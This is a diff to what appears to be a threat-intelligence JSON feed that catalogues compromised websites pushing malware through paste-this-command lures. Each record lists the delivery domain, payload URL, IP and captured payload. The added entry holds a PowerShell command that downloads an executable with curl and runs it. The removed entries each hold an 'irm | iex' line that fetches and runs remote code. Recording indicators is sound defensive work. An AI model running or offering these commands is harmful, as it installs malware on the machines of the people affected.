@@ -1,5 +1,29 @@
 [
   {
+    "UrlDomain": "www.biletfit.com",
+    "DeliveryUrl": [
+      "woodland-furniture.com"
+    ],
+    "PayloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "IP": [
+      "94.199.206.112"
+    ],
+    "Related": [
+      {
+        "Value": "iture.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "ResolvedDownloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "ReportId": "cmx7oxco30ejq0omle7mq08wh",
+    "ScannedAt": "2026-12-03T15:09:17.107000+00:00"
+  },
+  {
     "UrlDomain": "www.sternenwind.info",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -9912,65 +9936,5 @@
     ],
     "ReportId": "cmwxqo0010fn10omlohd8wq8e",
     "ScannedAt": "2026-11-26T16:00:18.255000+00:00"
-  },
-  {
-    "UrlDomain": "btbgroup.co.uk",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/zaffsru9nl/96a5a2fe13040cc4"
-    ],
-    "IP": [
-      "188.114.97.0"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/96a5a2fe13040cc4')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/zaffsru9nl/96a5a2fe13040cc4"
-    ],
-    "ReportId": "cmwxpfxxr0fi30omlvtp74p8o",
-    "ScannedAt": "2026-11-26T15:26:02.717000+00:00"
-  },
-  {
-    "UrlDomain": "apollostigers.co.uk",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/zaffsru9nl/6e127be45e3ae0a7"
-    ],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/6e127be45e3ae0a7')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/zaffsru9nl/6e127be45e3ae0a7"
-    ],
-    "ReportId": "cmwxozekr0ff00oml1mrfdppx",
-    "ScannedAt": "2026-11-26T15:13:11.099000+00:00"
-  },
-  {
-    "UrlDomain": "www.sonoboxstore.com",
-    "DeliveryUrl": [
-      "browse-login.info"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "185.177.154.156"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-login.info/83ce1560fce0ed88",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'browse-login[.]info/83ce1560fce0ed88'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-login.info/83ce1560fce0ed88"
-    ],
-    "ReportId": "cmwxoyrm40fd70oml5xlrq4dq",
-    "ScannedAt": "2026-11-26T15:12:41.320000+00:00"
   }
 ]
